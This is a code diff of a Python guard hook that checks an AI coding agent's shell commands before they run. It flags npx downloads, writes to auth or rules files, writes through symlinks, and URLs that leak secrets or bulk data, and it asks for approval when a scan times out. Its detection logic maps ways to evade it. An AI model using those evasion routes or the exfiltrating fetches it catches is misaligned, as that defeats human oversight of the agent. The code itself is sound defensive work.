                 out += [w for w in words[i + 1:i + 3] if not w.startswith("-")][:1]
             elif name in ("npm", "pnpm", "yarn", "bun"):
                 for k, w in enumerate(words[i + 1:], i + 1):
@@ -3523,30 +4187,33 @@ def npx_packages(rest):
         if o == "--":
             break
         if o in ("-p", "--package") and j < len(rest):
-            pkgs.append(rest[j])
+            pkgs.append((rest[j], True))
             j += 1
         elif o.startswith("--package="):
-            pkgs.append(o.split("=", 1)[1])
+            pkgs.append((o.split("=", 1)[1], True))
     if not pkgs and j < len(rest):
-        pkgs = [rest[j]]
-    return [p for p in pkgs if p and not p.startswith((".", "/", "~"))]
+        pkgs = [(rest[j], False)]
+    return [(p, named) for p, named in pkgs if p and not p.startswith((".", "/", "~"))]
 
 
-def npx_local(bases, spec):
-    """npx runs the spec without a download; a git or URL spec never is, an odd-shaped one counts (fail open)."""
+def npx_local(bases, spec, named=False):
+    """npx runs the spec without a download; a git or URL spec never is, an odd-shaped one counts (fail open). named: the spec
+    is a `-p`/`--package` value. A scoped name or a named package is local only as node_modules/<name> (libnpmexec looks
+    nowhere else); a bare unscoped name without a version is also local as a `.bin` entry or a program on PATH."""
     if ":" in spec:
         return False
     name = "@" + spec[1:].split("@", 1)[0] if spec.startswith("@") else spec.split("@", 1)[0]
     if not re.fullmatch(r"(@[\w.-]+/)?[\w.-]+", name):
         return True
     binary = name.rsplit("/", 1)[-1]
-    if any(d and os.access(os.path.join(d, binary), os.X_OK) for d in os.environ.get("PATH", "").split(os.pathsep)):
+    strict = named or spec.startswith("@") or "@" in spec
+    if not strict and any(d and os.access(os.path.join(d, binary), os.X_OK) for d in os.environ.get("PATH", "").split(os.pathsep)):
         return True
     for base in bases[:1] + bases[1:][-7:]:  # cwd and the latest `cd` targets bound the disk work
         d = resolve(base)
         for _ in range(64):
             modules = os.path.join(d, "node_modules")
-            if os.path.lexists(os.path.join(modules, ".bin", binary)) or os.path.isdir(os.path.join(modules, name)):
+            if (not strict and os.path.lexists(os.path.join(modules, ".bin", binary))) or os.path.isdir(os.path.join(modules, name)):
                 return True
             up = os.path.dirname(d)
             if up == d:
@@ -3623,7 +4290,7 @@ def npx_fetches(cwd, views):
         bases = [cwd]
         for seg in re.split(r"[;&|()`]", v):
             words = split_words(seg)
-            if words[:1] in (["cd"], ["pushd"]) and len(words) > 1:
+            if words[:1] in (["cd"], ["chdir"], ["pushd"]) and len(words) > 1:
                 bases.append(os.path.join(bases[-1], os.path.expanduser(words[1])))
             for i in exec_positions(words):
                 w, rest = words[i].rsplit("/", 1)[-1].lower(), words[i + 1:]
@@ -3667,7 +4334,7 @@ def npx_fetches(cwd, views):
                     continue
                 else:
                     continue
-                if any(not npx_local(bases, p) for p in pkgs):
+                if any(not npx_local(bases, p, named) for p, named in pkgs):
                     return True
     return False
 
@@ -3685,6 +4352,8 @@ def safe(check, *args):
 LOG_BYTES = 1 << 20
 SCAN_SECONDS = 4  # a backstop for the cost bound: the hook timeout is 10 s
 SCAN_COST = 1500000  # command-position words times words in one view: about a quarter second of scanning
+LINE_MAX = 131072  # JSON-escaped characters of a line the guard scans: Linux passes no longer argument to `bash -c`, and
+# scanning one takes seconds on a slow machine
 PATH_MAX = 1024  # bytes of a written path the guard resolves: macOS cannot open a longer one
 WRITTEN_MAX = 2000  # distinct written paths a Bash line may name: each is resolved on disk, about 0.1 s per 2000
 WRITTEN_SECONDS = 5  # from the start of the scan: past it, reading the written paths stops and the command asks; the
@@ -3716,30 +4385,9 @@ def log(reason, rule, tool):
     d_ = devos()
     if os.environ.get("DEVELOPER_OS_GUARD_LOG") == "off" or d_.uid() is None:  # no user id (native Windows): no log
         return
-    base = d_.data_base()
-    d = base + "/guard"
-    old = os.umask(0o077)
-    try:
-        if os.path.islink(base):  # before makedirs, which would create the directory behind the link
-            return
-        os.makedirs(d, exist_ok=True)
-        for p in (d, base):
-            if os.path.islink(p) or os.lstat(p).st_uid != d_.uid():
-                return
-        path = d + "/asks.jsonl"
-        if os.path.lexists(path) and os.lstat(path).st_size >= LOG_BYTES:
-            os.replace(path, path + ".1")
-        entry = {"ts": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime()), "reason": reason, "rule": rule, "tool": tool}
-        entry.update(safe(ask_ids) or {})
-        line = json.dumps(entry, separators=(",", ":")) + "\n"
-        # O_NOFOLLOW: no write through a planted link; O_NONBLOCK: a FIFO there fails instead of blocking.
-        fd = os.open(path, os.O_WRONLY | os.O_APPEND | os.O_CREAT | os.O_NOFOLLOW | os.O_NONBLOCK, 0o600)
-        try:
-            os.write(fd, line.encode("utf-8"))
-        finally:
-            os.close(fd)
-    finally:
-        os.umask(old)
+    entry = {"ts": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime()), "reason": reason, "rule": rule, "tool": tool}
+    entry.update(safe(ask_ids) or {})
+    d_.append_line("guard", "asks.jsonl", json.dumps(entry, separators=(",", ":")) + "\n", LOG_BYTES)
 
 
 def skips_added(tool, inp, path, mark=SKIP_MARK):
@@ -3770,25 +4418,44 @@ def test_file(cwd, path):
     return bool(TEST_PATH.search(where[len(root) + 1:] if where.startswith(root + os.sep) else where))
 
 
-def auth_path(cwd, path):
+def auth_path(cwd, path, outside=True):
     """AUTH_PATH and DOC_PATH relative to the project root, as given (`..` folded) and with symlinks resolved, so a
-    checkout under a directory named `auth` or `docs` neither asks for every file nor for none."""
+    checkout under a directory named `auth` or `docs` neither asks for every file nor for none. outside: a path in no
+    project is matched whole; without it, such a path is read in the repository that holds it, and passes in none."""
     base = cwd if isinstance(cwd, str) and os.path.isabs(cwd) else os.getcwd()
     joined = os.path.join(base, os.path.expanduser(path))
     # the root resolved first; the cwd as written for a path given through a link (`/var` for `/private/var` on macOS)
     roots = [r for r in (toplevel(cwd), os.path.realpath(base), os.path.normpath(base)) if r]
     for where in dict.fromkeys((os.path.normpath(joined), os.path.realpath(joined))):
-        rel = next((where[len(r) + 1:] for r in roots if where.startswith(r + os.sep)), where)
+        rel = next((where[len(r) + 1:] for r in roots if where.startswith(r + os.sep)), None)
+        if rel is None and AUTH_PATH.search(where):
+            rel = where if outside else repo_path(where)
+        if rel is None:
+            continue
         if AUTH_PATH.search(rel) and not DOC_PATH.search(rel):
             return True
     return False
 
 
+def repo_path(where):
+    """An absolute path relative to the git repository that holds it, or None when none does."""
+    d = os.path.dirname(where)
+    while not os.path.isdir(d):
+        d = os.path.dirname(d)
+    root = toplevel(d)
+    full = os.path.join(os.path.realpath(d), os.path.relpath(where, d))
+    return full[len(root) + 1:] if root and full.startswith(root + os.sep) else None
+
+
 def auth_written(cwd, targets, reds):
     """A Bash write (`sed -i`, a redirect, `cp`, `tee` ...) onto a path auth_path() matches."""
     words = [w for w, name in targets if name != "git-other" and name not in MODES and not name.startswith("dir:")]
-    return any(auth_path(cwd, bash_path(w)) for w in dict.fromkeys(words + reds)
+    return any(auth_path(cwd, bash_path(w), outside=False) for w in dict.fromkeys(words + reds)
                if w and w != "-" and not w.isdigit())
+
+
+AUTH_WORD = re.compile(r"auth|middleware|proxy", re.I)
+LINKING = re.compile(r"(?:^|[\s;&|()`/])ln\s|(?:^|[\s;&|()`/])cp\s[^;&|]{0,200}?-(?:[a-zA-Z]{0,20}[sl]|-symb|-link)", re.I)
 
 
 def piped_gate(line):
@@ -3851,6 +4518,7 @@ SLUG = re.compile(r"[A-Za-z0-9]{1,15}(?:-[A-Za-z0-9]{1,15}){3,}")
 SLUG_MAX = 120
 HEX_RUN = re.compile(r"[0-9a-fA-F]{80,}")
 QUERY_MAX = 512
+URL_MAX = 8192
 ENCODED_MAX = 96
 # A URL in a command line, whole: & and ? are part of it, so a split at command separators does not cut it.
 LINE_URL = re.compile(r"https?://[^\s'\"`;|()<>]+")
@@ -3866,6 +4534,8 @@ def leaks(url):
     """A URL a fetch would send a secret or bulk data with; a heuristic that misses a patient leak."""
     if not isinstance(url, str):
         return False
+    if len(url) > URL_MAX:  # bulk data whatever it holds, asked before any search runs over it
+        return True
     from urllib.parse import unquote  # here, not at the top: only a WebFetch pays for it
     u = unquote(unquote(url))
     query = u.split("#", 1)[0].partition("?")[2]
@@ -3919,9 +4589,10 @@ def mode():
 
 
 def loud(reason, rule=None):
-    """False when quieted or SOFT in AUTO_MODES; no env variable quiets an ask, since a project `env` block could set it."""
+    """False when quieted or SOFT in AUTO_MODES; no env variable quiets an ask, since a project `env` block could set it.
+    The reason key `noverify` quiets only its own rule: `hookspath` and `noverify-push` ask in every mode (D6)."""
     rule = rule or reason
-    if {reason, rule} & (safe(quiet) or frozenset()):
+    if ({rule} if reason == "noverify" else {reason, rule}) & (safe(quiet) or frozenset()):
         return False
     if rule in SOFT and safe(mode) in AUTO_MODES:
         SOFT_HITS.append((reason, rule))
@@ -4002,26 +4673,35 @@ def main():
     cmd = command(raw)
     if not cmd:
         return
+    if len(cmd) > LINE_MAX:  # before any scan, so the ask cannot arrive after the hook timeout, however slow the machine
+        ask("slow", tool=shell)
+        return
+    began = time.monotonic()  # before the first search over the line, so the views' time bound counts every one
+    if shell == "PowerShell":  # its continuation is a backquote: a line may end in a path's backslash
+        cmd = cmd.replace("\\\\\\n", "\\\\ \\n")
+    cmd = continued(cmd, False)  # before messages(), which reads a heredoc's lines as they stand
+    flat = continued(cmd, True)
     # What the views lose (they drop `$`); `cd` is read from the views below, where `\n` and quotes no longer hide it.
-    LINE.update(cwd=safe(hook_cwd, raw), tmpdir=TMPDIR_REF.search(cmd) is not None,
-                vars=re.search(r"[$`]", TMPDIR_REF.sub("", cmd)) is not None,
-                pushvar=PUSH_VAR.search(cmd.replace("\\\\\\n", " ")) is not None)
-    cmd = messages(cmd)
+    LINE.update(cwd=safe(hook_cwd, raw), tmpdir=TMPDIR_REF.search(flat) is not None,
+                vars=re.search(r"[$`]", TMPDIR_REF.sub("", flat)) is not None,
+                pushvar=push_var(flat.replace("\\\\\\n", "")))
+    cmd = continued(messages(cmd), True)
     # Read after messages(): a commit message that names push.default is no config the push reads.
     LINE["pushcfg"] = re.search(r"push\.default", cmd, re.I) is not None
     plain = decoded(cmd)  # a tab or newline in the line is `\t` or `\n` in cmd
     plain = cmd if plain is None else plain
     LINE["substvar"] = GCE_SUBST.search(cmd) is not None or GCE_SUBST.search(plain) is not None
+    LINE["spaced"] = spaced_config_runs(plain)
+    LINE["dlsub"] = "curl" in plain.lower() or "wget" in plain.lower()
+    LINE["dlsub"] = LINE["dlsub"] and arg_download(plain)
     # Quotes are not tracked: an extra ask costs one click, a missed install rewrites the lockfile.
     one = joined(cmd)
     views = list(dict.fromkeys([
         view(cmd, ";"), view(cmd, " "), view(cmd, ";", True), view(cmd, " ", True), view(cmd, " ", join_commas=True),
         view(cmd, ";", shell_ws=True), view(cmd, ";", True, shell_ws=True), view(one, ";"),
         view(cmd, ";", mask=True), view(cmd, " ", mask=True)]))
-    LINE["cd"] = any(re.search(r"(?:^|[\s;&|()`])(?:cd|pushd|popd)(?:[\s;&|()`]|$)", v) for v in views)
-    LINE["elsewhere"] = LINE["cd"] or any(re.search(r"(?:^|[\s/])git\s(?:\S+\s)*?(?:--git-dir|--work-tree)(?:[\s=]|$)", v)
-                                          for v in views)
-    began = time.monotonic()
+    LINE["cd"] = any(re.search(r"(?:^|[\s;&|()`])(?:cd|chdir|pushd|popd)(?:[\s;&|()`]|$)", v) for v in views)
+    LINE["elsewhere"] = LINE["cd"] or any(map(git_elsewhere, views))
     for v in views:
         # Past the hook timeout Claude Code would run the command unchecked, so a slow one asks instead.
         if time.monotonic() - began > SCAN_SECONDS or scan_cost(v) > SCAN_COST:
@@ -4045,40 +4725,71 @@ def main():
         reds = list(dict.fromkeys(redirect_targets(GLOB_GROUP.sub("*", u)) + entered_redirects(u.replace("\n", ";"))
                                   if u is not None else [
             w for v in views for w in redirect_targets(GLOB_GROUP.sub("*", v)) + entered_redirects(v)]))
+        targets = list(dict.fromkeys(t for ts in per_view for t in ts))
+        cwd = safe(hook_cwd, raw)
+        # The same writes read from the hook's directory, where a relative `cd` or link matters: every path is absolute then.
+        rooted, start = [], (cwd if isinstance(cwd, str) and os.path.isabs(cwd) else safe(os.getcwd) or "/",)
+        linking = any(LINKING.search(v) for v in views)
+        # a relative write after a `cd` into a relative directory (`cd .claude && echo {} > settings.json`) is read from the
+        # hook's directory too, so protected_written() sees the path the shell writes
+        if linking or LINE["cd"]:
+            if any(len(SEPARATOR.findall(v)) > ROOTED_MAX for v in views):  # a second walk of so many commands takes seconds
+                raise TimeoutError("rooted")
+            rooted = list(dict.fromkeys(
+                [t for v in views for t in operand_targets(v, start)] + [(w, ">") for v in (
+                    [u.replace("\n", ";")] if u is not None else views) for w in entered_redirects(v, start)]))
+        if linking:
+            links = {}
+            for v in views:
+                links.update(line_links(v, start))
+            linked_to = through_links(links, dict.fromkeys(rooted + targets + [(w, ">") for w in reds])) if links else []
+        else:
+            linked_to = []
+        # a quoted `>` is no write: the redirects of unquoted()'s reading, or of every view when it cannot read the line
+        scoped = writer_redirects([u] if u is not None else views, start) if agent(raw) in WRITERS else []
     except TimeoutError:  # a crafted line that outlasts the hook timeout would run unchecked: ask instead
         ask("slow", "slow-written", shell)
         return
     DEADLINE[0] = 0.0  # later checks call it inside safe(), where a raise would read as no hit
-    targets = list(dict.fromkeys(t for ts in per_view for t in ts))
-    cwd = safe(hook_cwd, raw)
     # each written path is resolved on disk: bound that work too, by their number and by the length of each (a path over
     # PATH_MAX cannot be opened, and resolving one costs time the hook does not have)
-    if len(targets) + len(reds) > WRITTEN_MAX or any(len(t if isinstance(t, str) else t[0]) > PATH_MAX for t in targets + reds):
+    if len(targets) + len(reds) + len(linked_to) > WRITTEN_MAX or len(rooted) > 2 * WRITTEN_MAX or len(
+            scoped) > 2 * WRITTEN_MAX or any(len(t if isinstance(t, str) else t[0]) > PATH_MAX
+                                             for t in targets + reds + rooted + scoped):
         ask("slow", "slow-written", shell)
         return
     CHECK_DEADLINE[0] = began + CHECK_SECONDS
     try:
-        if any(rules_file_written(v, ts) for v, ts in zip(views, per_view)):
+        if any(rules_file_written(v, ts) for v, ts in zip(views, per_view)) or any(
+                names_rules(w) for w, name in linked_to if name not in MODES and not name.startswith("into:")):
             ask("rules", "rules", shell)
-        elif kind := safe(protected_written, targets, reds):
+        elif kind := safe(protected_written, targets + linked_to + (rooted if LINE["cd"] else []), reds):
             ask(kind, kind, shell)
         elif safe(worktree_written, cwd, targets, reds, views) and loud("worktree", "worktree-bash"):
             ask("worktree", "worktree-bash", shell)
         elif safe(stashes, cwd, views) and loud("stash"):
             ask("stash", "stash", shell)
-        elif read_only(raw) and (redirect or any(writes(v) for v in views)) and loud("readonly"):
+        elif read_only(raw) and (redirect or any(writes(v) for v in views) or any(
+                w and not safe(scratch, w) for w, _ in linked_to)) and loud("readonly"):  # a path through a link the line makes
             ask("readonly", tool=shell)
         elif read_only(raw) and (out := sent(views, u, cmd)) and loud(*out):
             ask(*out, tool=shell)
         elif agent(raw) in WRITERS and any(writer_git(v, agent(raw)) for v in views) and loud("agentgit", "agentgit-" + agent(raw)):
             ask("agentgit", "agentgit-" + agent(raw), shell)
+        elif agent(raw) in WRITERS and (out := sent(views, u, cmd, False)) and loud(*out):
+            ask(*out, tool=shell)
+        elif any(safe(out_of_scope, agent(raw), cwd, p)
+                 for p in scoped + [w for w, name in linked_to if agent(raw) in WRITERS and name == ">" and not scratch(w)]) and loud(
+                "scope", "scope-" + agent(raw)):
+            ask("scope", "scope-" + agent(raw), shell)
         elif safe(delegate, raw, cwd) and any(delegate_git(v) for v in views) and loud("delegate"):
             ask("delegate", "delegate", shell)
         elif safe(project_command, cwd, views) and loud("project", "project-command"):
             ask("project", "project-command", shell)
         elif safe(npx_fetches, cwd, views) and loud("npx", "npx-download"):
             ask("npx", "npx-download", shell)
-        elif safe(auth_written, cwd, targets, reds) and loud("auth", "auth-path"):
+        elif safe(auth_written, cwd, targets + (rooted if linking or any(AUTH_WORD.search(v) for v in views) else []) + linked_to,
+                  reds) and loud("auth", "auth-path"):
             ask("auth", "auth-path", shell)
     except Slow:  # a link chain or a path walk the hook has no time for would run unchecked at the timeout: ask instead
         ask("slow", "slow-written", shell)
